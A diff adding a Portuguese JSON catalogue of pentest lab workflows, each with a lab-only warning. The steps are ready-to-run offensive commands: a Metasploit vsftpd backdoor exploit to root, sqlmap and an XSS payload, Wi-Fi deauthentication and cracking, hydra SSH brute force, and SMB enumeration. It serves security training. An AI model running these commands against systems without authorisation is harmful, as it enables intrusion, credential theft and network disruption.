@@ -1,0 +1,112 @@
+[
+  {
+    "id": "pentest-completo",
+    "titulo": "Invadir uma máquina do zero",
+    "objetivo": "Um pentest inteiro contra uma máquina de treino: do primeiro ping até virar root.",
+    "aviso": "Só no seu laboratório (ex.: Metasploitable). Contra terceiros sem autorização é crime.",
+    "passos": [
+      { "ferramenta": "nmap", "titulo": "Descobrir o alvo e as portas", "comando": "nmap -sV -sC -oA recon 10.0.2.15", "nota": "Anote os serviços e as versões; é a base de tudo." },
+      { "ferramenta": "enum4linux / smbclient", "titulo": "Enumerar os serviços abertos", "comando": "enum4linux -a 10.0.2.15", "nota": "Para cada porta, descubra o máximo: usuários, shares, banners." },
+      { "ferramenta": "searchsploit", "titulo": "Procurar uma falha conhecida", "comando": "searchsploit vsftpd 2.3.4", "nota": "Cruze a versão do serviço com exploits prontos." },
+      { "ferramenta": "msfconsole", "titulo": "Explorar e ganhar acesso", "comando": "use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS 10.0.2.15; run", "nota": "Confirme com whoami / id quem você virou." },
+      { "ferramenta": "linpeas / find", "titulo": "Escalar até root", "comando": "find / -perm -4000 -type f 2>/dev/null", "nota": "Procure SUID, sudo mal configurado ou kernel velho." },
+      { "ferramenta": "pandoc", "titulo": "Escrever o relatório", "comando": "pandoc relatorio.md -o relatorio.pdf", "nota": "Registre cada passo, a prova e a correção." }
+    ]
+  },
+  {
+    "id": "testar-site",
+    "titulo": "Testar um site / aplicação web",
+    "objetivo": "Mapear uma aplicação web de treino e achar falhas comuns (injeção, XSS).",
+    "aviso": "Use DVWA, Juice Shop ou um site seu. Testar site alheio sem autorização por escrito é crime.",
+    "passos": [
+      { "ferramenta": "whatweb", "titulo": "Identificar a tecnologia", "comando": "whatweb http://10.0.2.15", "nota": "Servidor, CMS e frameworks indicam por onde atacar." },
+      { "ferramenta": "gobuster", "titulo": "Achar páginas e pastas escondidas", "comando": "gobuster dir -u http://10.0.2.15 -w /usr/share/wordlists/dirb/common.txt", "nota": "Procure /admin, /backup, arquivos .php esquecidos." },
+      { "ferramenta": "burpsuite", "titulo": "Interceptar o tráfego", "comando": "burpsuite", "nota": "Configure o navegador para passar pelo proxy e veja cada requisição." },
+      { "ferramenta": "sqlmap", "titulo": "Testar injeção de SQL", "comando": "sqlmap -u \"http://10.0.2.15/page?id=1\" --batch --dbs", "nota": "Se achar, extraia só o suficiente para provar. Defesa: consultas parametrizadas." },
+      { "ferramenta": "navegador", "titulo": "Testar XSS", "comando": "<script>alert(1)</script>", "nota": "Coloque em campos de entrada. Defesa: escapar a saída." }
+    ]
+  },
+  {
+    "id": "mapear-rede",
+    "titulo": "Descobrir o que tem na sua rede",
+    "objetivo": "Levantar todas as máquinas ativas e os serviços que elas expõem.",
+    "aviso": "Só escaneie redes suas ou de laboratório.",
+    "passos": [
+      { "ferramenta": "ip / arp-scan", "titulo": "Saber em que rede você está", "comando": "ip addr; sudo arp-scan --localnet", "nota": "Descubra a faixa (ex.: 10.0.2.0/24)." },
+      { "ferramenta": "nmap", "titulo": "Listar quem está ligado", "comando": "nmap -sn 10.0.2.0/24", "nota": "Varredura leve, só para achar os IPs vivos." },
+      { "ferramenta": "nmap", "titulo": "Mapear portas e serviços de cada um", "comando": "nmap -sV 10.0.2.15", "nota": "Agora sim, fundo, máquina por máquina." }
+    ]
+  },
+  {
+    "id": "auditar-wifi",
+    "titulo": "Auditar a sua rede Wi-Fi",
+    "objetivo": "Capturar o handshake da sua própria rede e testar a força da senha.",
+    "aviso": "Só na SUA rede. Atacar Wi-Fi de terceiros é crime. Precisa de uma placa que entre em modo monitor.",
+    "passos": [
+      { "ferramenta": "airmon-ng", "titulo": "Ligar o modo monitor", "comando": "sudo airmon-ng start wlan0", "nota": "Cria a interface wlan0mon, que escuta todo o tráfego." },
+      { "ferramenta": "airodump-ng", "titulo": "Encontrar a sua rede", "comando": "sudo airodump-ng wlan0mon", "nota": "Anote o BSSID e o canal da sua rede." },
+      { "ferramenta": "airodump-ng", "titulo": "Capturar na sua rede", "comando": "sudo airodump-ng -c <canal> --bssid <bssid> -w captura wlan0mon", "nota": "Fica gravando à espera de um handshake." },
+      { "ferramenta": "aireplay-ng", "titulo": "Forçar um handshake", "comando": "sudo aireplay-ng --deauth 5 -a <bssid> wlan0mon", "nota": "Desconecta um aparelho seu; ele reconecta e gera o handshake." },
+      { "ferramenta": "aircrack-ng", "titulo": "Testar a senha", "comando": "aircrack-ng -w /usr/share/wordlists/rockyou.txt captura-01.cap", "nota": "Se a senha estiver na lista, ela aparece. Lição: use senha longa." }
+    ]
+  },
+  {
+    "id": "quebrar-senha",
+    "titulo": "Quebrar uma senha",
+    "objetivo": "Descobrir uma senha, online (num serviço) ou offline (de um hash).",
+    "aviso": "Só contra contas suas ou de treino.",
+    "passos": [
+      { "ferramenta": "hashid", "titulo": "Se for um hash, identificar o tipo", "comando": "hashid '$1$abc...'", "nota": "O tipo define o modo do John/hashcat." },
+      { "ferramenta": "hydra", "titulo": "Online: testar no serviço", "comando": "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.0.2.15", "nota": "Depende da rede e deixa rastro nos logs." },
+      { "ferramenta": "john", "titulo": "Offline: quebrar o hash", "comando": "john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt", "nota": "Rápido e silencioso, mas precisa já ter o hash." },
+      { "ferramenta": "hashcat", "titulo": "Offline com placa de vídeo", "comando": "hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt", "nota": "Muito mais veloz quando há GPU." }
+    ]
+  },
+  {
+    "id": "capturar-trafego",
+    "titulo": "Capturar e analisar tráfego",
+    "objetivo": "Ver os pacotes da rede e achar dados que passam sem criptografia.",
+    "aviso": "Capturar tráfego de terceiros é crime (Lei 9.296/1996). Só na sua rede de laboratório.",
+    "passos": [
+      { "ferramenta": "tcpdump", "titulo": "Gravar o tráfego", "comando": "sudo tcpdump -i eth0 -w captura.pcap", "nota": "Deixe rodando enquanto reproduz o que quer analisar." },
+      { "ferramenta": "wireshark", "titulo": "Abrir e filtrar", "comando": "wireshark captura.pcap", "nota": "Use o filtro ftp ou http para focar." },
+      { "ferramenta": "wireshark", "titulo": "Seguir uma conversa inteira", "comando": "botão direito → Seguir → Fluxo TCP", "nota": "Mostra login e senha em texto puro, se o protocolo não cifrar." }
+    ]
+  },
+  {
+    "id": "enumerar-smb",
+    "titulo": "Enumerar compartilhamentos de arquivos (SMB)",
+    "objetivo": "Descobrir pastas compartilhadas de uma máquina Windows/Samba e o que dá para ler.",
+    "aviso": "Só em máquinas suas ou de laboratório.",
+    "passos": [
+      { "ferramenta": "nmap", "titulo": "Confirmar que o SMB está aberto", "comando": "nmap -p139,445 -sV 10.0.2.15", "nota": "As portas 139 e 445 são o SMB." },
+      { "ferramenta": "smbmap", "titulo": "Listar shares e permissões", "comando": "smbmap -H 10.0.2.15", "nota": "Mostra o que você pode ler ou escrever em cada pasta." },
+      { "ferramenta": "enum4linux", "titulo": "Enumerar usuários e políticas", "comando": "enum4linux -a 10.0.2.15", "nota": "Junta tudo: usuários, grupos, shares." },
+      { "ferramenta": "smbclient", "titulo": "Entrar num share", "comando": "smbclient //10.0.2.15/tmp -N", "nota": "-N tenta sem senha; navegue como num FTP." }
+    ]
+  },
+  {
+    "id": "osint-dominio",
+    "titulo": "Investigar um domínio (OSINT)",
+    "objetivo": "Levantar informações públicas de um domínio sem tocar nos servidores dele.",
+    "aviso": "Use fontes públicas. Não ataque a infraestrutura sem autorização.",
+    "passos": [
+      { "ferramenta": "whois", "titulo": "Ver o registro do domínio", "comando": "whois exemplo.com", "nota": "Dono, datas e servidores de DNS." },
+      { "ferramenta": "theHarvester", "titulo": "Coletar e-mails e subdomínios", "comando": "theHarvester -d exemplo.com -b bing", "nota": "Junta o que está espalhado em buscadores." },
+      { "ferramenta": "dnsrecon", "titulo": "Mapear os registros de DNS", "comando": "dnsrecon -d exemplo.com", "nota": "Subdomínios revelam serviços internos." },
+      { "ferramenta": "amass", "titulo": "Enumerar subdomínios a fundo", "comando": "amass enum -d exemplo.com", "nota": "Desenha a superfície de ataque completa." }
+    ]
+  },
+  {
+    "id": "analisar-arquivo",
+    "titulo": "Analisar um arquivo suspeito",
+    "objetivo": "Olhar um arquivo desconhecido com segurança e extrair o que ele esconde.",
+    "aviso": "Faça numa VM isolada, sem rede, com snapshot. Nunca execute o arquivo.",
+    "passos": [
+      { "ferramenta": "file", "titulo": "Descobrir o que é", "comando": "file suspeito", "nota": "O nome engana; o conteúdo não." },
+      { "ferramenta": "exiftool", "titulo": "Ler os metadados", "comando": "exiftool suspeito", "nota": "Autor, data, GPS, software usado." },
+      { "ferramenta": "strings", "titulo": "Ver textos legíveis", "comando": "strings suspeito | less", "nota": "URLs, comandos e pistas aparecem aqui." },
+      { "ferramenta": "binwalk", "titulo": "Extrair conteúdo embutido", "comando": "binwalk -e suspeito", "nota": "Acha arquivos escondidos dentro de outros." }
+    ]
+  }
+]
